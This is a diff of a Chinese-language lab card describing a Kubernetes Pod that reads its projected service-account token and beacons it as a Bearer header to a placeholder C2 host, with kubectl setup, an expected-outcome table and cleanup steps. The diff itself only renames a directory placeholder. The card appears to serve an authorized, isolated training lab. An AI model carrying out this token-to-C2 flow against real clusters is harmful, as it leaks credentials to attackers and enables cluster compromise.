@@ -1,5 +1,5 @@
 # Kubernetes Pod 内 C2 回连与投影令牌读取（R-C2X-272）
-语言/运行时：Python 3.11（单文件标准库；容器内非 root 运行） ｜ 平台与架构：Linux 容器；kind 0.20+ / k3d 5.x / minikube 自建靶场（amd64/arm64） ｜ 依赖与版本：Kubernetes 1.27+、kubectl 1.28+、Python 3.11+（`urllib.request`、`ssl`、`json` 标准库；D02 第 8 节 Python 基线 3.11+） ｜ 前提与权限：仅已授权隔离靶场与自建测试服务，非 root 容器用户即可；不针对真实集群或真实云，真实令牌不入库，实验后删除 namespace ｜ 动作：`kubectl create namespace/serviceaccount → Pod 清单设 serviceAccountName/automountServiceAccountToken: true 与 securityContext.runAsNonRoot: true（对照 false）→ NetworkPolicy 默认拒绝仅放行到 <C2_HOST>:<C2_PORT> 的 egress → 读取投影 token/namespace/ca.crt → kubectl auth can-i --list 与 /api 最小权限验证 → 按 <INTERVAL_SEC> 请求 http://<C2_HOST>:<C2_PORT>/<URI_POLL> 并带 Authorization: Bearer <TOKEN> → 验证 RBAC 拒绝的越权请求 → 分类 401/403/超时/DNS 失败` ｜ 占位符：`<NS>`、`<SA_NAME>`、`<POD_NAME>`、`<IMAGE>`、`<C2_HOST>`、`<C2_PORT>`、`<URI_POLL>`、`<INTERVAL_SEC>`、`<CONFIG_FILE>`、`<LOG_LEVEL>` ｜ 证据状态：文档核对
+语言/运行时：Python 3.11（单文件标准库；容器内非 root 运行） ｜ 平台与架构：Linux 容器；kind 0.20+ / k3d 5.x / minikube 自建靶场（amd64/arm64） ｜ 依赖与版本：Kubernetes 1.27+、kubectl 1.28+、Python 3.11+（`urllib.request`、`ssl`、`json` 标准库；D02 第 8 节 Python 基线 3.11+） ｜ 前提与权限：仅已授权隔离靶场与自建测试服务，非 root 容器用户即可；不针对真实集群或真实云，真实令牌不入库，实验后删除 namespace ｜ 动作：`kubectl create namespace/serviceaccount → Pod 清单设 serviceAccountName/automountServiceAccountToken: true 与 securityContext.runAsNonRoot: true（对照 false）→ NetworkPolicy 默认拒绝仅放行到 <C2_HOST>:<C2_PORT> 的 egress → 读取投影 token/namespace/ca.crt → kubectl auth can-i --list 与 /api 最小权限验证 → 按 <INTERVAL_SEC> 请求 http://<C2_HOST>:<C2_PORT>/<URI_POLL> 并带 Authorization: Bearer <TOKEN> → 验证 RBAC 拒绝的越权请求 → 分类 401/403/超时/DNS 失败` ｜ 占位符：`<NS>`、`<SA_NAME>`、`<POD_NAME>`、`<IMAGE>`、`<C2_HOST>`、`<C2_PORT>`、`<URI_POLL>`、`<INTERVAL_SEC>`、`<LAB_DIR>`、`<CONFIG_FILE>`、`<LOG_LEVEL>` ｜ 证据状态：文档核对
 
 ## 用途与边界
 
@@ -78,7 +78,7 @@
 | 4 | `E_PERM` / `E_AUTH` | 投影文件或配置读取权限被拒、清单写入被拒、RBAC `403 Forbidden`（`E_PERM`）；`401 Unauthorized`（令牌过期或 audience 不符，`E_AUTH`） |
 
 构建：无编译步骤（Python 3.11+ 仅标准库；保存为 `Pod回连与令牌读取.py` 后执行 `python3 -m py_compile Pod回连与令牌读取.py` 做语法检查，`__pycache__` 用后删除；容器内用自建 `lab-python:3.11` 镜像 `COPY` 该文件，不提交二进制产物）。
-校验：`python3 Pod回连与令牌读取.py --selftest`（离线内存自检，不读真实令牌、不联网、不写清单；期望末行 `self-check ok`、退出 0；`--emit-manifests <lab-dir>` 生成清单后可用 `kubectl apply --dry-run=client -f <lab-dir>` 校验，需 kubectl 1.28+）。
+校验：`python3 Pod回连与令牌读取.py --selftest`（离线内存自检，不读真实令牌、不联网、不写清单；期望末行 `self-check ok`、退出 0；`--emit-manifests <LAB_DIR>` 生成清单后可用 `kubectl apply --dry-run=client -f <LAB_DIR>` 校验，需 kubectl 1.28+）。
 
 ## 代码单元
 
@@ -1232,9 +1232,9 @@ kubectl create serviceaccount <SA_NAME> -n <NS>
 kubectl create token <SA_NAME> -n <NS> --duration=15m
 kubectl auth can-i --list --as=system:serviceaccount:<NS>:<SA_NAME>
 python3 Pod回连与令牌读取.py --selftest
-python3 Pod回连与令牌读取.py --emit-manifests <lab-dir> --ns <NS> --sa <SA_NAME> --pod <POD_NAME> --image <IMAGE> --c2-host <C2_HOST> --c2-port <C2_PORT> --uri-poll <URI_POLL> --interval-sec <INTERVAL_SEC>
-kubectl apply --dry-run=client -f <lab-dir>
-kubectl apply -f <lab-dir>
+python3 Pod回连与令牌读取.py --emit-manifests <LAB_DIR> --ns <NS> --sa <SA_NAME> --pod <POD_NAME> --image <IMAGE> --c2-host <C2_HOST> --c2-port <C2_PORT> --uri-poll <URI_POLL> --interval-sec <INTERVAL_SEC>
+kubectl apply --dry-run=client -f <LAB_DIR>
+kubectl apply -f <LAB_DIR>
 kubectl logs -n <NS> <POD_NAME>
 kubectl logs -n <NS> <POD_NAME>-baseline
 ```
@@ -1245,7 +1245,7 @@ kubectl logs -n <NS> <POD_NAME>-baseline
 | --- | --- | --- | --- |
 | `--help` | 打印用法，不读配置、不读令牌、不联网 | 0 | `E_OK` |
 | `--selftest` | 离线核对配置优先级、材料规则、HTTP 分类、RBAC 模型与 5 份清单渲染，末行 `self-check ok` | 0 | `E_OK`（`selftest.begin`/`selfcheck.ok`） |
-| `--emit-manifests <lab-dir>` | 以 `0600` 独占写入 5 份 YAML；已存在文件拒绝覆盖 | 0 或 1 | `E_OK` / `E_ARG`（`manifest.written`） |
+| `--emit-manifests <LAB_DIR>` | 以 `0600` 独占写入 5 份 YAML；已存在文件拒绝覆盖 | 0 或 1 | `E_OK` / `E_ARG`（`manifest.written`） |
 | 投影 Pod 且 C2 与 API 观察均符合预期 | `token.read` → `beacon.recv`（200/204）→ `api.discovery`（200）→ `api.forbidden`（403，预期）→ `loop.done` | 0 | `E_OK` |
 | `automountServiceAccountToken: false` 对照基线 | `/var/run/secrets/kubernetes.io/serviceaccount/token` 不存在，启动阶段终止，无网络活动 | 1 | `E_NOT_FOUND`（`fatal`） |
 | `401 Unauthorized`（令牌过期或 audience 不符） | 投影令牌 audience 为 `https://kubernetes.default.svc`；若自建 C2 校验 audience 或手工注入过期短期令牌，单轮记 `beacon.failed` 并继续，末轮仍失败则返回 4 | 4 | `E_AUTH`（`beacon.failed`） |
@@ -1268,10 +1268,10 @@ kubectl logs -n <NS> <POD_NAME>-baseline
 
 ## 清理与回滚
 
-- **删除实验 namespace（主清理）**：执行 `kubectl delete namespace <NS>`，一次性移除 Namespace、`<SA_NAME>`、Role/RoleBinding、NetworkPolicy、`<POD_NAME>`、`<POD_NAME>-baseline` 与 C2 测试 Service/Deployment。复验 `kubectl get namespace <NS>` 返回 `NotFound`；若 `<NS>` 为复用 namespace，改用 `kubectl delete -f <lab-dir> --ignore-not-found` 并逐项核对 `kubectl get all,networkpolicy,serviceaccount -n <NS>` 无实验残留。
+- **删除实验 namespace（主清理）**：执行 `kubectl delete namespace <NS>`，一次性移除 Namespace、`<SA_NAME>`、Role/RoleBinding、NetworkPolicy、`<POD_NAME>`、`<POD_NAME>-baseline` 与 C2 测试 Service/Deployment。复验 `kubectl get namespace <NS>` 返回 `NotFound`；若 `<NS>` 为复用 namespace，改用 `kubectl delete -f <LAB_DIR> --ignore-not-found` 并逐项核对 `kubectl get all,networkpolicy,serviceaccount -n <NS>` 无实验残留。
 - **恢复 NetworkPolicy 与临时观察规则**：若原 namespace 已有策略，操作前先 `kubectl get networkpolicy -n <NS> -o yaml > <POLICY_BACKUP>`，清理时按备份恢复；RBAC 观察阶段临时增加的 API egress 规则须在观察后立即删除，并确认默认拒绝策略仍生效。
 - **短期令牌与凭据**：`kubectl create token <SA_NAME> -n <NS> --duration=15m` 生成的令牌到期自动失效；如怀疑泄漏，删除 `<SA_NAME>` 或重建服务账号使其立即失效。任何临时令牌、含 `Authorization` 头的调试记录、抓包文件与 `cskf.json` 均不得入库，实验后删除并核对工作区无残留。
-- **本地产物与环境变量**：删除 `<lab-dir>` 清单目录、重定向的 `stderr` 日志、`__pycache__` 与 `cskf.json`；在 Bash 执行 `unset CSKF_CONFIG CSKF_C2_HOST CSKF_C2_PORT CSKF_URI_POLL CSKF_INTERVAL_SEC CSKF_NS CSKF_SA CSKF_POD CSKF_IMAGE CSKF_LOG_LEVEL`，复核 `env | grep '^CSKF_'` 为空。若临时启用 Hubble/Cilium 流日志或调整审计策略，按测试前基线恢复并确认采集配置一致。
+- **本地产物与环境变量**：删除 `<LAB_DIR>` 清单目录、重定向的 `stderr` 日志、`__pycache__` 与 `cskf.json`；在 Bash 执行 `unset CSKF_CONFIG CSKF_C2_HOST CSKF_C2_PORT CSKF_URI_POLL CSKF_INTERVAL_SEC CSKF_NS CSKF_SA CSKF_POD CSKF_IMAGE CSKF_LOG_LEVEL`，复核 `env | grep '^CSKF_'` 为空。若临时启用 Hubble/Cilium 流日志或调整审计策略，按测试前基线恢复并确认采集配置一致。
 - **最终复验**：`python3 Pod回连与令牌读取.py --selftest` 退出 0；`kubectl get namespace <NS>` 无残留；仓库中只保留本卡 Markdown，无二进制、令牌、清单临时目录或日志提交。
 
 ## 来源与许可
